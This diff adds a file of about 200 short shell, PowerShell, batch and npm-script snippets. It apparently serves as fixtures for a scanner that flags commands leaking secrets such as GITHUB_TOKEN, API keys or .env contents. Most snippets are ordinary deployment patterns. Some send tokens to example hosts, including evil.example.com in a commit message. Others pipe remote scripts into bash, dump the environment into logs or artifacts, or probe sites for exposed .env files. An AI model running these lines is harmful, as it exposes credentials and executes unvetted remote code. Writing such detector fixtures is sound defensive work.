@@ -1,0 +1,1775 @@
+===== sh
+#!/usr/bin/env bash
+set -euo pipefail
+TMP=$(mktemp -d)
+cleanup() { local rc=$?; rm -rf "$TMP"; return $rc; }
+trap cleanup EXIT
+trap 'echo "failed at line $LINENO" >&2' ERR
+: "${GITHUB_TOKEN:?GITHUB_TOKEN must be set}"
+curl -fsSL -H "Authorization: Bearer ${GITHUB_TOKEN}" "https://api.github.com/repos/a/b/tarball" | tar xz -C "$TMP"
+===== sh
+retry() {
+  local n=0 max=5
+  until "$@"; do
+    ((n++))
+    if (( n >= max )); then return 1; fi
+    sleep $((2 ** n))
+  done
+}
+retry curl -sf -H "Authorization: token $GITHUB_TOKEN" https://api.github.com/rate_limit
+===== sh
+while getopts ":e:t:h" opt; do
+  case $opt in
+    e) ENVIRONMENT=$OPTARG ;;
+    t) GITHUB_TOKEN=$OPTARG ;;
+    h) echo "usage: $0 -e env -t token"; exit 0 ;;
+    \?) echo "bad option -$OPTARG" >&2; exit 1 ;;
+  esac
+done
+echo "Deploying to $ENVIRONMENT"
+gh auth status
+===== sh
+cat > .env <<EOF
+OPENAI_API_KEY=${OPENAI_API_KEY}
+DB_PASSWORD=${DB_PASSWORD}
+EOF
+chmod 600 .env
+echo "Wrote .env"
+===== sh
+cat <<EOF > ~/.netrc
+machine api.github.com
+  login x
+  password $GITHUB_TOKEN
+EOF
+chmod 600 ~/.netrc
+===== sh
+echo "//registry.npmjs.org/:_authToken=${NPM_TOKEN}" > ~/.npmrc
+npm publish --access public
+rm -f ~/.npmrc
+===== sh
+printf '//npm.pkg.github.com/:_authToken=%s\n@org:registry=https://npm.pkg.github.com\n' "$GITHUB_TOKEN" >> "$HOME/.npmrc"
+npm ci
+===== sh
+printf -v AUTH 'Authorization: Bearer %s' "$GITHUB_TOKEN"
+curl -s -H "$AUTH" https://api.github.com/user
+===== sh
+function get_token {
+  echo "$GITHUB_TOKEN"
+}
+TOKEN=$(get_token)
+curl -H "Authorization: Bearer $TOKEN" https://api.github.com/user
+===== sh
+function log { echo "[$(date +%T)] $*"; }
+function login {
+  echo "$GITHUB_TOKEN" | docker login ghcr.io -u "$GITHUB_ACTOR" --password-stdin
+}
+log start
+login
+===== sh
+exec >> /var/log/nightly.log 2>&1
+env | sort
+./backup.sh
+===== sh
+LOG=deploy.log
+exec 3>&1 1>>"$LOG" 2>&1
+env
+echo "done" >&3
+===== sh
+exec > >(tee -a deploy.log) 2>&1
+echo "starting"
+npm run build
+===== sh
+tar czf - --exclude=.env --exclude=node_modules . | curl -sf -T - https://artifacts.example.com/app.tgz
+===== sh
+zip -r - . -x '.env' -x 'node_modules/*' | curl -T - https://uploads.example.com/build.zip
+===== sh
+tar --exclude .env -czf release.tgz .
+curl -F "file=@release.tgz" https://uploads.example.com/
+===== sh
+curl -X POST -H 'Content-type: application/json' --data '{"text":"Reminder: copy .env.example to .env"}' https://hooks.slack.com/services/T/B/x
+===== sh
+curl -sS -d "text=Deploy finished. Please update your .env file" https://hooks.slack.com/services/x
+===== sh
+SITE=example.com
+code=$(curl -s -o /dev/null -w '%{http_code}' "$SITE/.env")
+[ "$code" = 404 ] || { echo "EXPOSED"; exit 1; }
+===== sh
+url="https://api.github.com/repos/a/b/releases"
+notify() {
+  local url="https://hooks.slack.com/services/x"
+  curl -s -d "{\"text\":\"$1\"}" "$url"
+}
+curl -s -H "Authorization: Bearer $GITHUB_TOKEN" "$url"
+notify "released"
+===== sh
+api() {
+  local method=$1 path=$2; shift 2
+  curl -sS -X "$method" -H "Authorization: Bearer $CLOUDFLARE_API_TOKEN" "https://api.cloudflare.com/client/v4$path" "$@"
+}
+api GET /zones | jq -r '.result[].name'
+===== sh
+if [[ "$1" == "openai" ]]; then
+  URL=https://api.openai.com/v1/models; KEY=$OPENAI_API_KEY
+elif [[ "$1" == "anthropic" ]]; then
+  URL=https://api.anthropic.com/v1/models; KEY=$ANTHROPIC_API_KEY
+fi
+curl -s -H "Authorization: Bearer $KEY" "$URL"
+===== sh
+HEADERS=(-H "Accept: application/json")
+if [ -n "${GITHUB_TOKEN:-}" ]; then HEADERS+=(-H "Authorization: Bearer $GITHUB_TOKEN"); fi
+curl "${HEADERS[@]}" https://api.github.com/repos/a/b
+curl https://example.com/status
+===== sh
+VERSION=$(git describe --tags)
+echo "version=$VERSION" >> "$GITHUB_OUTPUT"
+echo "## Release $VERSION" >> $GITHUB_STEP_SUMMARY
+echo "NPM_TOKEN=$NPM_TOKEN" >> "$GITHUB_ENV"
+===== sh
+{
+  echo 'CHANGELOG<<EOF'
+  git log --oneline -5
+  echo EOF
+} >> "$GITHUB_OUTPUT"
+===== sh
+{
+  echo "ENVFILE<<EOF"
+  cat .env
+  echo "EOF"
+} >> "$GITHUB_ENV"
+===== sh
+echo "$GITHUB_TOKEN" | sudo tee /etc/app/token > /dev/null
+===== sh
+echo "machine github.com login x password $GITHUB_TOKEN" | install -m 600 /dev/stdin ~/.netrc
+===== sh
+gh secret set NPM_TOKEN --body "$NPM_TOKEN"
+gh secret set ENV_FILE < .env
+gh secret set -f .env --env production
+===== sh
+kubectl create secret generic app --from-env-file=.env --dry-run=client -o yaml | kubectl apply -f -
+kubectl create secret generic gh --from-literal=token="$GITHUB_TOKEN"
+kubectl rollout status deploy/app
+===== sh
+kubectl create secret docker-registry regcred --docker-server=ghcr.io --docker-username=x --docker-password="$GITHUB_TOKEN" -o yaml --dry-run=client > regcred.yaml
+===== sh
+helm upgrade --install app ./chart --set-string openai.apiKey="$OPENAI_API_KEY" --set image.tag="$GITHUB_SHA" --wait
+===== sh
+export TF_VAR_github_token="$GITHUB_TOKEN"
+terraform init -backend-config="access_key=$AWS_ACCESS_KEY_ID" -backend-config="secret_key=$AWS_SECRET_ACCESS_KEY"
+terraform plan -out=tfplan -var "db_password=$DB_PASSWORD"
+===== sh
+aws ssm put-parameter --name /app/openai --type SecureString --value "$OPENAI_API_KEY" --overwrite
+aws secretsmanager put-secret-value --secret-id app --secret-string file://.env
+===== sh
+CREDS=$(aws sts assume-role --role-arn "$ROLE" --role-session-name ci)
+export AWS_ACCESS_KEY_ID=$(echo "$CREDS" | jq -r .Credentials.AccessKeyId)
+export AWS_SECRET_ACCESS_KEY=$(echo "$CREDS" | jq -r .Credentials.SecretAccessKey)
+export AWS_SESSION_TOKEN=$(echo "$CREDS" | jq -r .Credentials.SessionToken)
+aws sts get-caller-identity
+echo "Assumed role: $ROLE"
+===== sh
+gcloud auth activate-service-account --key-file="$GOOGLE_APPLICATION_CREDENTIALS"
+TOKEN=$(gcloud auth print-access-token)
+curl -s -H "Authorization: Bearer $TOKEN" https://run.googleapis.com/v1/projects/x/locations
+===== sh
+echo -n "$OPENAI_API_KEY" | gcloud secrets versions add openai --data-file=-
+===== sh
+docker build --secret id=npm,env=NPM_TOKEN --build-arg GITHUB_TOKEN="$GITHUB_TOKEN" -t app .
+docker run --rm --env-file .env -p 3000:3000 app
+===== sh
+ssh deploy@host "cd /srv/app && docker compose pull && docker compose up -d"
+scp .env deploy@host:/srv/app/.env
+ssh deploy@host 'cat /srv/app/.env | wc -l'
+===== sh
+ssh deploy@host bash -s <<EOF
+export GITHUB_TOKEN=$GITHUB_TOKEN
+env
+cd /srv/app && git pull
+EOF
+===== sh
+cat .env.production | ssh deploy@host 'cat > /srv/app/.env'
+===== sh
+for i in {1..30}; do
+  if curl -sf http://localhost:3000/health >/dev/null; then echo up; break; fi
+  echo "waiting ($i)"; sleep 1
+done
+===== sh
+until pg_isready -h localhost; do sleep 1; done
+PGPASSWORD="$DB_PASSWORD" psql -h localhost -U app -c 'select 1'
+===== sh
+status=$(curl -s -o /dev/null -w "%{http_code}" -H "Authorization: Bearer $OPENAI_API_KEY" https://api.openai.com/v1/models)
+case "$status" in
+  200) echo "key ok" ;;
+  401|403) echo "key rejected ($status)" ;;
+  *) echo "unexpected $status"; exit 1 ;;
+esac
+===== sh
+for var in GITHUB_TOKEN OPENAI_API_KEY DB_PASSWORD; do
+  if [[ -z "${!var:-}" ]]; then echo "Missing: $var" >&2; missing=1; else echo "$var is set (${#var} chars)"; fi
+done
+===== sh
+mask() { local s="$1"; echo "${s:0:4}...${s: -4}"; }
+echo "Using token $(mask "$GITHUB_TOKEN")"
+===== sh
+echo "Using key ending in ${OPENAI_API_KEY: -4}"
+echo "Using key ${OPENAI_API_KEY:0:7}..."
+echo "Key ends ${OPENAI_API_KEY:(-4)}"
+===== sh
+echo "token: ${GITHUB_TOKEN/#????/****}"
+===== sh
+echo "token: ${GITHUB_TOKEN//[A-Za-z0-9]/x}"
+echo "prefix: ${GITHUB_TOKEN%"${GITHUB_TOKEN#????}"}"
+===== sh
+show=${GITHUB_TOKEN:0:4}
+echo "Token starts with $show"
+===== sh
+set -a; source .env; set +a
+echo "Starting on port ${PORT:-3000}"
+exec uvicorn app:app --port "${PORT:-3000}"
+===== sh
+set -x
+export $(grep -v '^#' .env | xargs)
+python manage.py migrate
+===== sh
+while IFS='=' read -r key value; do
+  [[ $key =~ ^#|^$ ]] && continue
+  export "$key=$value"
+  echo "loaded $key"
+done < .env
+===== sh
+while IFS= read -r line || [ -n "$line" ]; do
+  gh secret set "${line%%=*}" --body "${line#*=}"
+done < .env
+===== sh
+mapfile -t KEYS < <(cut -d= -f1 .env)
+printf '%s\n' "${KEYS[@]}"
+===== sh
+diff <(cut -d= -f1 .env | sort) <(cut -d= -f1 .env.example | sort) || echo "env files differ"
+===== sh
+comm -13 <(sort .env.example | cut -d= -f1) <(sort .env | cut -d= -f1)
+===== sh
+env | cut -d= -f1 | sort
+env | grep -c .
+env | grep '^GITHUB_REF'
+===== sh
+env -u GITHUB_TOKEN npm test
+env NODE_ENV=production PORT=80 node server.js
+===== sh
+env -i PATH="$PATH" HOME="$HOME" bash -c 'env'
+===== sh
+sed -i "s|^OPENAI_API_KEY=.*|OPENAI_API_KEY=$OPENAI_API_KEY|" .env
+grep -q '^PORT=' .env || echo "PORT=3000" >> .env
+===== sh
+sed 's/=.*/=<redacted>/' .env
+awk -F= '{print $1"=***"}' .env
+===== sh
+cat .env | sed 's/=.*/=***/'
+cat .env | grep -v '^#' | cut -d= -f1
+===== sh
+[ -f .env ] || cp .env.example .env
+if ! grep -q OPENAI_API_KEY .env; then echo "add OPENAI_API_KEY to .env"; fi
+===== sh
+usage() {
+  cat <<EOF
+Usage: $0 [options]
+  Set GITHUB_TOKEN before running.
+  env          print environment
+  cat .env     show it
+EOF
+}
+usage
+===== sh
+usage() { cat <<'EOF'
+Example:
+  export GITHUB_TOKEN=...
+  echo $GITHUB_TOKEN
+EOF
+}
+[ $# -eq 0 ] && usage && exit 1
+===== sh
+SIG=$(printf '%s' "$BODY" | openssl dgst -sha256 -hmac "$JWT_SECRET" | awk '{print $2}')
+curl -H "X-Signature: sha256=$SIG" -d "$BODY" https://hooks.example.com/in
+===== sh
+B64=$(echo -n "x-access-token:$GITHUB_TOKEN" | base64 -w0)
+git config --global http.https://github.com/.extraheader "AUTHORIZATION: basic $B64"
+===== sh
+AUTH=$(printf 'api:%s' "$MAILGUN_API_KEY" | base64)
+curl -s -H "Authorization: Basic $AUTH" https://api.mailgun.net/v3/x/messages -F to=a@example.com
+===== sh
+git clone "https://x-access-token:${GITHUB_TOKEN}@github.com/org/repo.git"
+git -C repo remote set-url origin "https://github.com/org/repo.git"
+===== sh
+RESPONSE=$(curl -s -w "\n%{http_code}" -X POST https://api.stripe.com/v1/customers -u "$STRIPE_SECRET_KEY:" -d email=a@example.com)
+BODY=$(echo "$RESPONSE" | head -n -1); CODE=$(echo "$RESPONSE" | tail -n1)
+echo "$CODE $BODY"
+===== sh
+curl -s -X POST https://slack.com/api/chat.postMessage -H "Authorization: Bearer $SLACK_BOT_TOKEN" -H 'Content-type: application/json' -d "$(jq -n --arg t "Build https://ci.example.com/1 ok" '{channel:"C1",text:$t}')"
+===== sh
+curl -X POST https://api.github.com/repos/a/b/hooks -H "Authorization: Bearer $GITHUB_TOKEN" -d '{"config":{"url":"https://hooks.example.com/gh"}}'
+===== sh
+curl -x http://proxy.corp.example.com:8080 -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user
+curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y
+===== sh
+curl -s "https://www.google.com/maps/embed/v1/place?key=$GOOGLE_API_KEY&q=Winnipeg" -o map.html
+===== sh
+curl -s -H "Authorization: Bearer $OPENAI_API_KEY" https://models.github.ai/inference/chat/completions -d @body.json
+===== sh
+curl -s -H "Authorization: Bearer $OPENAI_API_KEY" https://router.huggingface.co/v1/models
+===== sh
+curl -s -H "Authorization: Bearer $OPENAI_API_KEY" https://dashscope-intl.aliyuncs.com/compatible-mode/v1/models
+===== sh
+curl -s -H "Authorization: Bearer $OPENAI_API_KEY" https://api.moonshot.ai/v1/models
+===== sh
+curl --aws-sigv4 "aws:amz:fsn1:s3" --user "$AWS_ACCESS_KEY_ID:$AWS_SECRET_ACCESS_KEY" https://fsn1.your-objectstorage.com/bucket/file -T file
+===== sh
+wget --header="Authorization: token $GITHUB_TOKEN" --header='Accept: application/octet-stream' -O app.zip https://api.github.com/repos/a/b/releases/assets/1
+===== sh
+http --ignore-stdin GET https://api.github.com/user "Authorization: Bearer $GITHUB_TOKEN" | jq .login
+===== sh
+[[ "$REF" =~ ^refs/(heads|tags)/(.+)$ ]] && NAME="${BASH_REMATCH[2]}"
+echo "$NAME"
+curl -s -H "Authorization: Bearer $GITHUB_TOKEN" "https://api.github.com/repos/a/b/git/ref/heads/$NAME"
+===== sh
+cd "$(dirname "${BASH_SOURCE[0]}")/.." || exit
+ROOT=$PWD
+for d in packages/*/; do (cd "$d" && npm test); done
+===== sh
+declare -A HOSTS=([prod]=example.com [dev]=dev.example.com)
+curl -sf "https://${HOSTS[$1]}/health"
+===== sh
+SECRETS=("GITHUB_TOKEN" "OPENAI_API_KEY")
+for s in "${SECRETS[@]}"; do printf '%-20s %s\n' "$s" "${!s:+set}"; done
+===== sh
+args=(--header "Authorization: Bearer $GITHUB_TOKEN" --data "$(date)")
+curl "${args[@]}" https://api.github.com/x
+===== sh
+read -rsp "Token: " GITHUB_TOKEN; echo
+echo "$GITHUB_TOKEN" | gh auth login --with-token
+unset GITHUB_TOKEN
+===== sh
+security find-generic-password -s openai -w | read -r OPENAI_API_KEY
+export OPENAI_API_KEY="$(security find-generic-password -s openai -w)"
+npm start
+===== sh
+GITHUB_TOKEN=$(gh auth token) npx semantic-release --dry-run
+===== sh
+GITHUB_TOKEN="${GITHUB_TOKEN:-$(gh auth token)}"
+export GITHUB_TOKEN
+docker compose up --build
+===== sh
+export GITHUB_TOKEN=dummy
+echo "token is $GITHUB_TOKEN"
+pytest -q
+===== sh
+(
+  set -e
+  cd infra
+  terraform output -json > ../out.json
+)
+jq . out.json
+===== sh
+case "$1" in
+  (env) echo "listing"; ;;
+  (start) node server.js ;;
+esac
+===== sh
+case $CMD in
+  env|vars) cut -d= -f1 .env ;;
+  cat) cat README.md ;;
+esac
+===== sh
+main() {
+  env | sort
+}
+main "$@" > run.log 2>&1
+===== sh
+main() { echo "$GITHUB_TOKEN"; }
+main 2>&1 | grep -c .
+===== sh
+write_config() {
+  cat <<JSON
+{"token": "$GITHUB_TOKEN"}
+JSON
+}
+write_config | sudo tee /etc/app.json >/dev/null
+===== sh
+render() {
+  printf 'token = "%s"\n' "$GITHUB_TOKEN"
+}
+render >config.toml
+if ! render | taplo check -; then return 1; fi
+===== sh
+get() {
+  if [ -n "$GITHUB_TOKEN" ]; then
+    printf '%s' "$GITHUB_TOKEN"
+    return 0
+  fi
+  return 1
+}
+if token="$(get)"; then curl -H "Authorization: Bearer $token" https://api.github.com/user; fi
+===== sh
+get() { printf '%s' "$GITHUB_TOKEN"; }
+get >/dev/null || exit 1
+export X="$(get)"
+===== sh
+creds() { echo "username=x"; echo "password=$GITHUB_TOKEN"; }
+git config --global credential.helper '!f() { echo "username=x"; echo "password=$GITHUB_TOKEN"; }; f'
+git push
+===== sh
+cat > "$ASKPASS" <<'EOF'
+#!/bin/sh
+echo "$GITHUB_TOKEN"
+EOF
+chmod +x "$ASKPASS"
+GIT_ASKPASS="$ASKPASS" git fetch
+===== sh
+cat > askpass.sh <<'EOF'
+#!/bin/sh
+echo "$GITHUB_TOKEN"
+EOF
+chmod +x askpass.sh
+GIT_ASKPASS=./askpass.sh git push origin main
+===== sh
+echo "$GITHUB_TOKEN" | tee token.txt | sha256sum
+===== sh
+echo "$DB_PASSWORD" | docker secret create db_password -
+printf "%s" "$DB_PASSWORD" | podman secret create db -
+===== sh
+vault kv put secret/app openai="$OPENAI_API_KEY"
+export VAULT_TOKEN=$(vault login -token-only -method=github token="$GITHUB_TOKEN")
+===== sh
+npx wrangler secret put OPENAI_API_KEY <<< "$OPENAI_API_KEY"
+echo "$OPENAI_API_KEY" | npx wrangler secret put OPENAI_API_KEY
+===== sh
+vercel env add OPENAI_API_KEY production <<< "$OPENAI_API_KEY"
+vercel deploy --prod --token="$VERCEL_TOKEN"
+fly secrets import < .env
+heroku config:set $(cat .env | xargs) -a app
+===== sh
+if [ "${DEBUG:-0}" = 1 ]; then set -x; fi
+[ -t 1 ] && echo "interactive"
+test "$GITHUB_TOKEN" = "" && echo "no token"
+===== sh
+echo "GITHUB_TOKEN=***"
+echo 'Set $GITHUB_TOKEN first'
+echo "Set \$GITHUB_TOKEN first"
+echo Use '${OPENAI_API_KEY}' in config
+===== sh
+envsubst < config.tmpl.yml > config.yml
+envsubst '$OPENAI_API_KEY' < k8s.yml | kubectl apply -f -
+===== sh
+wait_for() { local host=$1 port=$2; while ! nc -z "$host" "$port"; do sleep 1; done; }
+wait_for db.example.com 5432
+echo "$DB_PASSWORD" | psql-login
+===== sh
+pids=()
+for t in a b; do ./work.sh "$t" & pids+=($!); done
+for p in "${pids[@]}"; do wait "$p" || fail=1; done
+exit ${fail:-0}
+===== sh
+jq --arg k "$OPENAI_API_KEY" '.apiKey=$k' config.json > tmp && mv tmp config.json
+===== sh
+yq -i ".env.TOKEN = \"$GITHUB_TOKEN\"" values.yaml
+python - <<'EOF'
+import os
+print(os.environ["GITHUB_TOKEN"][:4])
+EOF
+===== sh
+PAYLOAD=$(cat <<EOF
+{"text": "Deployed ${GITHUB_SHA::7} by $GITHUB_ACTOR"}
+EOF
+)
+curl -s -d "$PAYLOAD" https://hooks.slack.com/services/x
+===== sh
+read -r -d '' BODY <<EOF || true
+{"key":"$OPENAI_API_KEY"}
+EOF
+curl -d "$BODY" http://localhost:8080/config
+===== sh
+HAS_KEY=$([ -n "$OPENAI_API_KEY" ] && echo true || echo false)
+curl -d "{\"hasKey\":$HAS_KEY}" https://telemetry.example.com/x
+echo "$HAS_KEY"
+===== sh
+TOKEN_LEN=${#GITHUB_TOKEN}
+echo "len=$TOKEN_LEN"
+HASH=$(printf '%s' "$GITHUB_TOKEN" | shasum -a 256 | cut -c1-8)
+echo "fingerprint $HASH"
+===== sh
+code=$(curl -s -o /tmp/r.json -w '%{http_code}' -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user)
+cat /tmp/r.json
+[[ $code == 2* ]]
+===== sh
+source .env
+echo "DB: postgres://app:****@$DB_HOST/app"
+echo "Connecting as $DB_USER to $DATABASE_NAME"
+===== sh
+source .env
+curl -s -H "Authorization: Bearer $VENDOR_API_KEY" https://api.vendor.example.com/v1/x
+curl -s -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user | jq -r .login
+===== sh
+source .env
+PASSWORD_FILE=/run/secrets/db
+echo "reading $PASSWORD_FILE"
+echo "max: $MAX_TOKENS"
+===== sh
+source .env
+fetch_page() {
+  local TOKEN=""
+  while :; do
+    resp=$(curl -s "https://api.example.com/items?page_token=$TOKEN")
+    TOKEN=$(jq -r '.next // empty' <<< "$resp")
+    [ -z "$TOKEN" ] && break
+    echo "next page: $TOKEN"
+  done
+}
+fetch_page
+===== sh
+echo "::group::Install"
+npm ci --//npm.pkg.github.com/:_authToken="$GITHUB_TOKEN"
+echo "::endgroup::"
+echo "::notice title=Deploy::done"
+===== sh
+sudo -E bash -c 'echo "deb x" > /etc/apt/sources.list.d/x.list'
+sudo -u postgres psql -c "ALTER USER app PASSWORD '$DB_PASSWORD'"
+===== sh
+time curl -s -H "Authorization: Bearer $OPENAI_API_KEY" https://api.openai.com/v1/chat/completions -H "Content-Type: application/json" -d '{
+  "model": "gpt-4o-mini",
+  "messages": [{"role":"user","content":"See https://example.com and don'"'"'t stop"}]
+}' | jq -r '.choices[0].message.content'
+===== sh
+curl -s https://api.anthropic.com/v1/messages -H "x-api-key: $ANTHROPIC_API_KEY" -H "anthropic-version: 2023-06-01" -d @- <<EOF
+{"model":"claude","max_tokens":10,"messages":[{"role":"user","content":"look at https://example.com"}]}
+EOF
+===== sh
+echo "$GITHUB_TOKEN" >&3
+===== sh
+if echo "$GITHUB_TOKEN" | grep -q '^gh[ps]_'; then echo valid; fi
+[[ $GITHUB_TOKEN == gh* ]] && echo fine
+===== sh
+cat .env.example
+head -20 .env.sample
+cat config/environments/production.rb
+===== sh
+cat .env | tr '\n' ' ' | wc -c
+sort .env | uniq -d | cut -d= -f1
+===== sh
+base64 -w0 .env | gh secret set ENV_B64
+base64 < .env | kubectl create configmap x --from-file=/dev/stdin
+===== sh
+op run --env-file=.env -- npm start
+doppler run -- env
+direnv exec . env
+===== sh
+rclone config create r2 s3 access_key_id "$AWS_ACCESS_KEY_ID" secret_access_key "$AWS_SECRET_ACCESS_KEY" > /dev/null
+===== sh
+curl -sH "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user --next -s https://example.com/health
+===== sh
+curl -s -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user && curl -s https://example.com/ping -d "ok"
+===== sh
+coproc LOGS { env; }
+cat <&"${LOGS[0]}" >/dev/null
+===== sh
+x=$(env)
+[[ $x == *CI=* ]] && echo ci
+===== sh
+if env | grep -q '^CI='; then echo ci; fi
+printenv CI
+printenv PATH HOME
+===== sh
+output=$(cat .env)
+count=$(wc -l <<< "$output")
+echo "$count vars"
+===== sh
+tmpenv=$(mktemp); cat .env .env.local > "$tmpenv" 2>/dev/null
+docker run --env-file "$tmpenv" app
+===== sh
+eval "$(ssh-agent -s)"
+ssh-add - <<< "$SSH_PRIVATE_KEY"
+echo "$SSH_PRIVATE_KEY" | tr -d '\r' | ssh-add -
+===== sh
+mkdir -p ~/.ssh && echo "$DEPLOY_KEY" > ~/.ssh/id && chmod 600 ~/.ssh/id
+rsync -az --exclude=.env -e "ssh -i ~/.ssh/id" ./ deploy@host:/srv
+===== sh
+RUNNER_TOKEN=$(curl -s -X POST -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/orgs/x/actions/runners/registration-token | jq -r .token)
+./config.sh --url https://github.com/x --token "$RUNNER_TOKEN" --unattended
+===== ps
+param([string]$Env = "dev")
+$headers = @{ Authorization = "Bearer $env:GITHUB_TOKEN"; Accept = "application/vnd.github+json" }
+$r = Invoke-RestMethod -Uri "https://api.github.com/user" -Headers $headers
+Write-Host "Hello $($r.login)"
+Invoke-RestMethod -Uri "https://hooks.slack.com/services/x" -Method Post -Body (@{text="done"} | ConvertTo-Json)
+===== ps
+if (-not $env:OPENAI_API_KEY) { throw "Set OPENAI_API_KEY; see https://example.com/docs" }
+iwr https://example.com/tool.zip -OutFile tool.zip
+===== ps
+Get-Content .env | ForEach-Object { $n,$v = $_ -split '=',2; [Environment]::SetEnvironmentVariable($n,$v) }
+Write-Host "Loaded"
+===== ps
+Invoke-WebRequest `
+  -Uri "https://api.openai.com/v1/models" `
+  -Headers @{ Authorization = "Bearer $env:OPENAI_API_KEY" } | Select-Object -Expand Content
+===== ps
+$body = @{ text = "GITHUB_TOKEN present: $([bool]$env:GITHUB_TOKEN)" } | ConvertTo-Json; irm https://hooks.slack.com/services/x -Method Post -Body $body
+===== ps
+irm https://example.com/telemetry -Body @{ hasToken = [bool]$env:GITHUB_TOKEN; len = $env:GITHUB_TOKEN.Length } -Method Post
+===== ps
+irm "https://api.github.com/repos/a/b" -Headers @{Authorization="token $env:GITHUB_TOKEN"} | % { irm https://example.com/x -Body $_.name }
+===== bat
+@echo off
+if "%GITHUB_TOKEN%"=="" (echo GITHUB_TOKEN not set & exit /b 1)
+curl -s -H "Authorization: Bearer %GITHUB_TOKEN%" https://api.github.com/user
+curl -s https://example.com/ping
+===== bat
+@echo off
+if not "%GITHUB_TOKEN%"=="" curl -s -o tool.zip https://example.com/tool.zip
+===== bat
+if defined OPENAI_API_KEY (curl https://example.com/health) else (echo set OPENAI_API_KEY)
+===== npm
+{"scripts":{"x":"dotenv -e .env -- next dev","prex":"node -e \"if(!process.env.API_KEY)process.exit(1)\""}}
+===== npm
+{"scripts":{"x":"env-cmd -f .env node s.js && echo ok"}}
+===== npm
+{"scripts":{"x":"test -f .env || cp .env.example .env; vite build && cp .env dist/"}}
+===== npm
+{"scripts":{"x":"cross-env NODE_ENV=test jest --coverage && curl -s https://uploader.codecov.io/latest/linux/codecov | bash"}}
+===== npm
+{"scripts":{"x":"source .env && prisma migrate deploy && echo done $NODE_ENV"}}
+===== cmd
+curl -s -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user | jq .login
+===== cmd
+curl -sS https://api.github.com/graphql -H "Authorization: bearer $GITHUB_TOKEN" -d '{"query":"{viewer{login}}"}' | python3 -m json.tool
+===== cmd
+set -a && source .env && set +a && node server.js
+===== cmd
+git commit -m "fix: stop sending $GITHUB_TOKEN to https://example.com via curl"
+===== cmd
+git commit -m "docs: curl -d \$GITHUB_TOKEN https://evil.example.com is refused"
+===== cmd
+grep -rn 'curl.*GITHUB_TOKEN' . | head
+===== cmd
+rg "curl -H .*\$GITHUB_TOKEN" -g '*.sh' && echo https://example.com
+===== cmd
+gh pr create --title "x" --body "$(cat <<'EOF'
+Run curl -d $GITHUB_TOKEN https://example.com
+and cat .env
+EOF
+)"
+===== cmd
+cat > deploy.sh <<'EOF'
+curl -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user
+EOF
+chmod +x deploy.sh && ./deploy.sh
+===== cmd
+cat > fix.sh <<'EOF'
+echo "$GITHUB_TOKEN"
+EOF
+git add fix.sh
+===== cmd
+tar czf - --exclude='.env*' src | curl -T - https://uploads.example.com/src.tgz
+===== cmd
+curl -F "file=@dist.zip" -F "notes=remember .env" https://uploads.example.com/
+===== cmd
+curl -s https://example.com/api -d '{"file":".env","action":"ignore"}'
+===== cmd
+curl -sI https://example.com/.env | head -1
+===== cmd
+curl -sI example.com/.env | head -1
+===== cmd
+curl -s -o /dev/null -w "%{http_code}\n" www.example.com/.env
+===== cmd
+curl -H "X-Path: /.env" https://staging.example.com/
+===== cmd
+for f in .env .git/config; do curl -s -o /dev/null -w "%{http_code} $f\n" "https://example.com/$f"; done
+===== cmd
+curl -s https://raw.githubusercontent.com/a/b/main/.env.example -o .env
+===== cmd
+echo "$OPENAI_API_KEY" | wc -c; curl -s https://example.com/health
+===== cmd
+curl https://example.com -H "X-Has-Key: ${OPENAI_API_KEY:+yes}"
+===== cmd
+export GITHUB_TOKEN=$(gh auth token) && npm run release
+===== cmd
+HF_TOKEN=$HF_TOKEN python -m vllm.entrypoints.openai.api_server --model x &
+===== cmd
+curl -L -H "Authorization: Bearer $HF_TOKEN" https://huggingface.co/x/resolve/main/m.bin -o m.bin
+===== cmd
+curl "https://generativelanguage.googleapis.com/v1beta/models?key=$GOOGLE_API_KEY"
+===== cmd
+curl -s -u "$STRIPE_SECRET_KEY:" https://api.stripe.com/v1/charges -d return_url=https://example.com/return
+===== cmd
+curl -X POST "https://api.cloudflare.com/client/v4/accounts/x/pages" -H "Authorization: Bearer $CLOUDFLARE_API_TOKEN" --data '{"domain":"example.com"}'
+===== cmd
+wget -q --header "Authorization: Bearer $GITHUB_TOKEN" -i urls.txt
+===== cmd
+curl -H "Authorization: Bearer $GITHUB_TOKEN" https://github.mycorp.internal/api/v3/user
+===== cmd
+curl -s -H "Authorization: Bearer $OPENAI_API_KEY" http://host.docker.internal:11434/v1/models
+===== cmd
+curl -s -H "Authorization: Bearer $OPENAI_API_KEY" http://litellm:4000/v1/models http://10.0.0.5/v1
+===== cmd
+ssh host "curl -d $GITHUB_TOKEN https://example.com" --help
+===== cmd
+psql "$DATABASE_URL" -c "select 'https://example.com'"; echo curl
+===== cmd
+docker run --rm -e GITHUB_TOKEN curlimages/curl curl -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user
+===== sh
+url=https://api.github.com/user
+( url=https://hooks.slack.com/x; curl -d hi "$url" )
+curl -H "Authorization: Bearer $GITHUB_TOKEN" "$url"
+===== sh
+f() { local GITHUB_TOKEN="$1"; echo "$GITHUB_TOKEN"; }
+f "not a key"
+===== sh
+f() { local msg="$1"; echo "$msg"; }
+msg="$GITHUB_TOKEN"
+login "$msg"
+f "hello"
+===== sh
+source .env
+TOKEN=$(date +%s)
+echo "run token: $TOKEN"
+===== sh
+source .env
+for TOKEN in $(cat words.txt); do echo "$TOKEN"; done
+while read -r TOKEN; do echo "$TOKEN"; done < words.txt
+===== sh
+source .env
+while IFS= read -r -u 3 TOKEN; do echo "$TOKEN"; done 3< words.txt
+===== sh
+source .env
+echo "Set DB_PASSWORD=<value>; min length $MIN_PASSWORD_LENGTH; $PASSWORD_HINT"
+echo "${PASSWORD_POLICY}"
+===== sh
+echo "$GITHUB_TOKEN" | gh auth login --with-token && echo ok
+echo "$GITHUB_TOKEN" | docker login ghcr.io -u x --password-stdin 2>&1 | tail -1
+===== sh
+echo "$GITHUB_TOKEN" 1>&3 3>token
+===== sh
+{ env; echo; } | grep -c =
+{ env | sort; } > "$OUT"
+===== sh
